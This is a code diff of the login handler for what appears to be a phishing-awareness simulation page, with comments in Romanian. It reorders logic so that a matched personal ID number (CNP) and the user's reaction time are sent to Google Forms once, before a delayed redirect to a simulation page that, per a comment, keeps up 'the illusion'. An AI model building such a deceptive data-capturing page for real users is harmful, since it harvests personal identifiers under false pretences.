@@ -74,29 +74,32 @@ $(document).ready(function () {
 
         var reactionTime = ((Date.now() - pageOpenTime) / 1000).toFixed(2);
 
-        function redirectWithDelay(url) {
-            setTimeout(function() {
-                window.location.href = url;
-            }, 800); 
-        }
-
-       // =========================
+        // =========================
         // SUCCES (DOAR PENTRU USERI VALIDAȚI)
         // =========================
         function success(tipContUrl) {
-            // 1. Redirecționarea trebuie să se execute MEREU pentru a menține iluzia
-            redirectWithDelay("simulare.html?tip_cont=" + tipContUrl);
+            var url_destinatie = "simulare.html?tip_cont=" + tipContUrl;
 
-            // 2. Blocăm DOAR trimiterea repetată de date către Google Forms (ca să nu ai spam în Excel)
-            if (localStorage.getItem("success_" + token)) return;
+            // 1. Dacă utilizatorul s-a logat deja în această sesiune: redirecționare INSTANTĂ
+            if (localStorage.getItem("success_" + token)) {
+                window.location.href = url_destinatie;
+                return; // Oprim aici, redirecționează și nu mai trimite duplicate la Google Forms
+            }
+
+            // 2. Dacă este PRIMA logare cu succes în această sesiune:
             localStorage.setItem("success_" + token, "1");
 
-            // 3. Trimitem datele strict prima dată
+            // Trimitem datele către Google Forms
             send("user_introdus", inputVal, "");
             
             setTimeout(function() {
                 send("logare_succes", inputVal, reactionTime);
             }, 250); 
+
+            // Redirecționăm cu 0.8 secunde întârziere pentru a lăsa request-urile de mai sus să plece
+            setTimeout(function() {
+                window.location.href = url_destinatie;
+            }, 800);
         }
 
         if (cnpPattern.test(inputVal)) {
